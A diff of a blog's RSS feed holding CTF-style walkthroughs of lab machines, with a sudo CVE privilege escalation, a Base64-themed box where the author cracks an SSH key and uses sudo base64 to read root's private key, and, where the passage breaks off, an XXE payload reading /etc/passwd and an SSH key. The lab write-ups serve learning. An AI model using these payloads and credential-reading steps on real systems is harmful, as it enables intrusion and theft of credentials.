+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh helena@sysadmins.hsm
+</span></span></code></pre></div><p>Password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PerfectIsTheEnemyOfDone223!
+</span></span></code></pre></div><p><img alt="SSH Access" loading="lazy" src="/images/hsm/sysadmins/ssh_helena.png"></p>
+<p>Initial access was successfully obtained as <strong>helena</strong>.</p>
+<hr>
+<h2 id="post-exploitation">Post-Exploitation</h2>
+<p>After obtaining a shell I performed basic local enumeration.</p>
+<h3 id="sudo-permissions">Sudo Permissions</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="Sudo" loading="lazy" src="/images/hsm/sysadmins/sudo_helena.png"></p>
+<p>No immediately useful sudo permissions were available.</p>
+<p>Only one normal user existed on the system.</p>
+<p><img alt="Users" loading="lazy" src="/images/hsm/sysadmins/only_helena.png"></p>
+<p>No interesting SUID binaries were present.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="SUID" loading="lazy" src="/images/hsm/sysadmins/no_suid.png"></p>
+<p>No exploitable Linux capabilities were found.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>getcap -r / 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="Capabilities" loading="lazy" src="/images/hsm/sysadmins/no_cap.png"></p>
+<p>Since <code>curl</code> was installed, I transferred <strong>LinPEAS</strong> to the target for further enumeration.</p>
+<p><img alt="curl" loading="lazy" src="/images/hsm/sysadmins/curl_exist.png"></p>
+<p>LinPEAS reported the installed version of <strong>sudo</strong> as vulnerable to <strong>CVE-2025-32463</strong>.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>Searching for a proof of concept led me to the following repository:</p>
+<ul>
+<li><a href="https://github.com/pr0v3rbs/CVE-2025-32463_chwoot">https://github.com/pr0v3rbs/CVE-2025-32463_chwoot</a></li>
+</ul>
+<p><img alt="PoC" loading="lazy" src="/images/hsm/sysadmins/google_cve.png"></p>
+<p>Running the exploit successfully resulted in a root shell.</p>
+<p><img alt="Root" loading="lazy" src="/images/hsm/sysadmins/root.png"></p>
+<p>The machine was successfully compromised.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>SNMP
+</span></span><span style="display:flex;"><span>waserby:butterfly
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SSH
+</span></span><span style="display:flex;"><span>helena:PerfectIsTheEnemyOfDone223!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>f47e15d6b346cb443b77f71fb2b2d946
+</span></span></code></pre></div><h3 id="root">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>2c0ae869620220c3ee66afb9c91e9ed7
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Port Scan
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Anonymous FTP
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Information Disclosure (Password Leak)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Web Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Username Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SNMPv3 Password Bruteforce
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Sensitive Data Exposure (SSH Credentials)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>SSH Access
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Local Enumeration
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Vulnerable sudo (CVE-2025-32463)
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation
+</span></span><span style="display:flex;"><span>    ↓
+</span></span><span style="display:flex;"><span>Root
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://github.com/peass-ng/PEASS-ng/tree/master/linPEAS">PEASS-ng – LinPEAS</a></li>
+<li><a href="https://github.com/pr0v3rbs/CVE-2025-32463_chwoot">CVE-2025-32463 Proof of Concept (chwoot)</a></li>
+<li><a href="https://github.com/evilsocket/legba">Legba</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Baseme - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/baseme/</link>
       <pubDate>Wed, 22 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/baseme/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.34&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by abusing Base64-encoded resources, and escalate privileges through a misconfigured sudo rule allowing access to sensitive files.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/baseme/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.34 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.14.2
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed two exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Baseme machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.34</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by abusing Base64-encoded resources, and escalate privileges through a misconfigured sudo rule allowing access to sensitive files.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/baseme/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.34 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 7.9p1 Debian 10+deb10u2
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.14.2
+</span></span></code></pre></div><p>The scan revealed two exposed services:</p>
+<ul>
+<li>SSH on port <code>22</code></li>
+<li>HTTP on port <code>80</code></li>
+</ul>
+<p>The web application was the obvious starting point.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Visiting the web page displayed what appeared to be a Base64-encoded string.</p>
+<p><img alt="HTTP page" loading="lazy" src="/images/hmv/baseme/http.png"></p>
+<p>Inspecting the page source revealed the following HTML comment:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span><span style="color:#75715e">&lt;!-- iloveyou youloveyou shelovesyou helovesyou weloveyou theyhatesme --&gt;</span>
+</span></span></code></pre></div><p><img alt="Page source" loading="lazy" src="/images/hmv/baseme/http_src.png"></p>
+<p>Decoding the Base64 string displayed on the page revealed the following message:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>ALL, absolutely ALL that you need is in BASE64.
+</span></span><span style="display:flex;"><span>Including the password that you need :)
+</span></span><span style="display:flex;"><span>Remember, BASE64 has the answer to all your questions.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>-lucas
+</span></span></code></pre></div><p>The message introduced the username <code>lucas</code> and strongly hinted that everything required to solve the machine was Base64 encoded.</p>
+<p>At this point, I attempted to authenticate over SSH using the words from the HTML comment as the password, including Base64-encoded variations, but none were successful.</p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Since the hint repeatedly referenced Base64, I generated a Base64-encoded wordlist from SecLists and used it for directory brute forcing.</p>
+<p>First, I generated a list from the medium DirBuster wordlist:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#66d9ef">$(</span>cat /opt/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt<span style="color:#66d9ef">)</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$i<span style="color:#e6db74">&#34;</span> | base64
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span> &gt; misc/dir_medium_64
+</span></span></code></pre></div><p>Unfortunately, this did not reveal anything useful.</p>
+<p>Next, I generated a Base64 version of the common wordlist:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#66d9ef">$(</span>cat /opt/wordlists/seclists/Discovery/Web-Content/common.txt<span style="color:#66d9ef">)</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$i<span style="color:#e6db74">&#34;</span> | base64
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span> &gt; misc/common_64
+</span></span></code></pre></div><p>This time, two interesting paths were discovered:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>aWRfcnNhCg==
+</span></span><span style="display:flex;"><span>cm9ib3RzLnR4dAo=
+</span></span></code></pre></div><p><img alt="Directory discovery" loading="lazy" src="/images/hmv/baseme/gobus_common_64.png"></p>
+<hr>
+<h3 id="recovering-the-ssh-key">Recovering the SSH Key</h3>
+<p>Requesting the first path returned a very large Base64 blob.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s http://10.10.10.34/aWRfcnNhCg<span style="color:#f92672">==</span>
+</span></span></code></pre></div><p><img alt="Downloading the key" loading="lazy" src="/images/hmv/baseme/curl_sshkey_64.png"></p>
+<p>After decoding it, the content was identified as an SSH private key.</p>
+<p><img alt="Decoded SSH key" loading="lazy" src="/images/hmv/baseme/curl_ssh.png"></p>
+<p>The second path did not return any useful data.</p>
+<p><img alt="Other endpoint" loading="lazy" src="/images/hmv/baseme/other_curl_nothing.png"></p>
+<p>Since the earlier message mentioned the user <code>lucas</code>, I attempted to authenticate using the recovered key.</p>
+<p>SSH accepted the key but requested its passphrase.</p>
+<p><img alt="SSH passphrase" loading="lazy" src="/images/hmv/baseme/ssh_need_pass.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Initially, I attempted to crack the passphrase using RockYou:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh2john creds/ssh_web &gt; misc/ssh_hash
+</span></span><span style="display:flex;"><span>john --wordlist<span style="color:#f92672">=</span>~/wordlists/rockyou.txt misc/ssh_hash
+</span></span></code></pre></div><p>Since the machine revolved around Base64, I instead generated a Base64-encoded version of the RockYou wordlist.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#66d9ef">$(</span>cat ~/wordlists/rockyou-50.txt<span style="color:#66d9ef">)</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    echo <span style="color:#e6db74">&#34;</span>$i<span style="color:#e6db74">&#34;</span> | base64
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span> &gt; misc/rock_64
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>john --wordlist<span style="color:#f92672">=</span>misc/rock_64 misc/ssh_hash
+</span></span></code></pre></div><p><img alt="Passphrase recovered" loading="lazy" src="/images/hmv/baseme/john_pass_suc.png"></p>
+<p>The recovered passphrase successfully unlocked the private key.</p>
+<p>Using the decrypted key, I authenticated as <code>lucas</code>.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/baseme/ssh_lucas.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="lucas--root">lucas → root</h3>
+<p>The first thing I checked was the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/baseme/sudo_perm.png"></p>
+<p>The user could execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/base64
+</span></span></code></pre></div><p>as any user without supplying a password.</p>
+<p>Although <code>base64</code> cannot execute commands directly, it can read files that the invoking user normally cannot access.</p>
+<p>I used it to read root&rsquo;s private SSH key:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u root /usr/bin/base64 /root/.ssh/id_rsa
+</span></span></code></pre></div><p><img alt="Reading root SSH key" loading="lazy" src="/images/hmv/baseme/sudo_root_key.png"></p>
+<p>After copying the output and decoding it locally, the root private key was recovered.</p>
+<p><img alt="Decoded root key" loading="lazy" src="/images/hmv/baseme/decode_root_key.png"></p>
+<p>Using the recovered key, I authenticated directly as <code>root</code>.</p>
+<p><img alt="Root SSH login" loading="lazy" src="/images/hmv/baseme/ssh_root.png"></p>
+<p>Root access was obtained.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>User: lucas
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SSH Private Key:
+</span></span><span style="display:flex;"><span>aWxvdmV5b3UK
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMV8nnJAJAJA
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMVFKBS64
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>System - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/system/</link>
       <pubDate>Wed, 22 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/system/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.35&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by exploiting an XXE vulnerability to recover SSH credentials, and escalate privileges through Python library hijacking.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/system/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.35 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.4p1 Debian 5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    nginx 1.18.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and an Nginx web server were exposed, making the web application the obvious starting point.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the System machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.35</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by exploiting an XXE vulnerability to recover SSH credentials, and escalate privileges through Python library hijacking.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/system/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.35 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.4p1 Debian 5
+</span></span><span style="display:flex;"><span>80/tcp open  http    nginx 1.18.0
+</span></span></code></pre></div><p>Only SSH and an Nginx web server were exposed, making the web application the obvious starting point.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing to the website presented a registration page.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/system/http.png"></p>
+<p>Submitting the registration form did not appear to perform any useful action.</p>
+<p><img alt="Registration page" loading="lazy" src="/images/hmv/system/http_reg.png">
+Inspecting the page source revealed a JavaScript function that generated an XML document and submitted it to <code>magic.php</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-javascript" data-lang="javascript"><span style="display:flex;"><span><span style="color:#66d9ef">function</span> <span style="color:#a6e22e">XMLFunction</span>() {
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">var</span> <span style="color:#a6e22e">xml</span> <span style="color:#f92672">=</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#39;&lt;?xml version=&#34;1.0&#34; encoding=&#34;UTF-8&#34;?&gt;&#39;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;details&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;email&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">$</span>(<span style="color:#e6db74">&#34;#email&#34;</span>).<span style="color:#a6e22e">val</span>() <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;/email&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;password&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">$</span>(<span style="color:#e6db74">&#34;#password&#34;</span>).<span style="color:#a6e22e">val</span>() <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;/password&gt;&#34;</span> <span style="color:#f92672">+</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;&lt;/details&gt;&#34;</span>;
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">xmlhttp</span>.<span style="color:#a6e22e">open</span>(<span style="color:#e6db74">&#34;POST&#34;</span>, <span style="color:#e6db74">&#34;magic.php&#34;</span>, <span style="color:#66d9ef">true</span>);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">xmlhttp</span>.<span style="color:#a6e22e">send</span>(<span style="color:#a6e22e">xml</span>);
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p><img alt="JavaScript XML generation" loading="lazy" src="/images/hmv/system/js_xml.png"></p>
+<p>Since user-controlled XML was being processed by the server, the application appeared to be a good candidate for XXE testing.</p>
+<hr>
+<h3 id="xxe">XXE</h3>
+<p>The following payload was submitted:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-xml" data-lang="xml"><span style="display:flex;"><span><span style="color:#75715e">&lt;?xml version=&#34;1.0&#34; encoding=&#34;UTF-8&#34;?&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!DOCTYPE foo [
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">&lt;!ENTITY xxe SYSTEM &#34;file:///etc/passwd&#34;&gt;</span>
+</span></span><span style="display:flex;"><span>]&gt;
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;details&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;email&gt;</span>&amp;xxe;<span style="color:#f92672">&lt;/email&gt;</span>
+</span></span><span style="display:flex;"><span>    <span style="color:#f92672">&lt;password&gt;</span>void<span style="color:#f92672">&lt;/password&gt;</span>
+</span></span><span style="display:flex;"><span><span style="color:#f92672">&lt;/details&gt;</span>
+</span></span></code></pre></div><p>The response successfully returned the contents of <code>/etc/passwd</code>, confirming the XXE vulnerability.</p>
+<p><img alt="Reading /etc/passwd" loading="lazy" src="/images/hmv/system/xxe_passwd.png"></p>
+<p>From the output, the user <code>david</code> was identified.</p>
+<p><img alt="Reading /etc/passwd" loading="lazy" src="/images/hmv/system/david_xxe.png"></p>
+<hr>
+<h3 id="reading-sensitive-files">Reading Sensitive Files</h3>
+<p>I first attempted to recover David&rsquo;s SSH private key using the XXE vulnerability.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/home/david/.ssh/id_rsa
+</span></span></code></pre></div><p>The file was successfully read.</p>
+<p><img alt="SSH key" loading="lazy" src="/images/hmv/system/xxe_ssh.png"></p>
+<p>Although the private key was successfully recovered, it turned out to be a rabbit hole. SSH authentication with the key failed, so I continued searching for other sensitive files.</p>
+<p><img alt="SSH failed" loading="lazy" src="/images/hmv/system/ssh_nop.png"></p>
+<p>Further enumeration was required.</p>
+<p>Using <code>wfuzz</code>, I searched for additional interesting files within David&rsquo;s home directory.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wfuzz <span style="color:#ae81ff">\
